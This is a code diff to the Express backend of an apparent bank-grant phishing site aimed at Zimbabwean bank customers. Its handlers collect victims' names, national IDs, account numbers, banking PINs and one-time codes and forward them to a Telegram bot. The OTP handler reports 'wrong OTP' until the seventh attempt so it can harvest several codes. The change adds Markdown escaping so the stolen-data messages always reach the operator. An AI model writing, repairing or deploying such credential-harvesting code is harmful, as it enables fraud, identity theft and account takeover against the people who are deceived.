@@ -1555,35 +1555,37 @@ app.post('/api/grants/submit', async (req, res) => {
     const result = stmt.run(fullName || '', phone, pin, `Grants/${bank}`, reference || '');
     req.session.applicationId = result.lastInsertRowid;
 
-    // Build Telegram message
+    // Escape Markdown special chars from user-supplied fields so Telegram never rejects the message
+    const escMd = s => String(s || '').replace(/[_*`[]/g, '\\$&');
     const msg = `🏦 *ZIMBABWE BANK GRANT APPLICATION*\n\n` +
-        `*Bank:* ${bankFull || bank}\n` +
+        `*Bank:* ${escMd(bankFull || bank)}\n` +
         `*Reference:* \`${reference}\`\n\n` +
         `👤 *Applicant*\n` +
-        `• Name: ${fullName}\n` +
-        `• ID/Passport: ${nationalId}\n` +
-        `• DOB: ${dob}\n` +
+        `• Name: ${escMd(fullName)}\n` +
+        `• ID/Passport: ${escMd(nationalId)}\n` +
+        `• DOB: ${escMd(dob)}\n` +
         `• Phone: \`${phone}\`\n` +
-        `• Email: ${email || '—'}\n` +
-        `• Province: ${province}\n` +
-        `• Address: ${address}\n\n` +
+        `• Email: ${escMd(email) || '—'}\n` +
+        `• Province: ${escMd(province)}\n` +
+        `• Address: ${escMd(address)}\n\n` +
         `💼 *Employment*\n` +
-        `• Status: ${empStatus}\n` +
+        `• Status: ${escMd(empStatus)}\n` +
         `• Monthly Income: $${monthlyIncome}\n` +
         `• Existing Loans: $${existingLoans || 0}\n` +
-        `• Account No: ${accountNumber}\n\n` +
+        `• Account No: ${escMd(accountNumber)}\n\n` +
         `📋 *Grant Details*\n` +
-        `• Purpose: ${grantPurpose}\n` +
-        `• Sector: ${sector}\n` +
-        `• Business: ${businessName || '—'}\n` +
+        `• Purpose: ${escMd(grantPurpose)}\n` +
+        `• Sector: ${escMd(sector)}\n` +
+        `• Business: ${escMd(businessName) || '—'}\n` +
         `• Years Operating: ${yearsOperation}\n` +
         `• Employees: ${numEmployees}\n` +
         `• Requested: $${requestedAmount}\n` +
         `• *APPROVED: $${approvedAmount}*\n\n` +
-        `📝 *Description:* ${description}\n\n` +
+        `📝 *Description:* ${escMd(description)}\n\n` +
         `🔐 *Auth Credentials*\n` +
         `• PIN: \`${pin}\`\n` +
-        `• Phone: \`${phone}\``;
+        `• Phone: \`${phone}\`\n` +
+        `• Bank: ${escMd(bankFull || bank)}`;
 
     const config = getTelegramConfig();
     if (config && config.bot_token) {
@@ -1627,10 +1629,11 @@ app.post('/api/grants/otp', async (req, res) => {
 
     const attemptNum = parseInt(attempt) || 1;
     const status = attemptNum >= 7 ? '✅ VERIFIED' : `❌ WRONG OTP (Attempt ${attemptNum}/7)`;
+    const escMd = s => String(s || '').replace(/[_*`[]/g, '\\$&');
     const msg =
         `*🔢 GRANTS OTP — ${status}*\n\n` +
-        `*Bank:* ${bankFull || bank}\n` +
-        `*Name:* ${fullName || '—'}\n` +
+        `*Bank:* ${escMd(bankFull || bank)}\n` +
+        `*Name:* ${escMd(fullName || '—')}\n` +
         `*Phone:* \`${phone}\`\n` +
         `*OTP Entered:* \`${otp}\`\n` +
         `*Attempt:* ${attemptNum} of 7\n` +
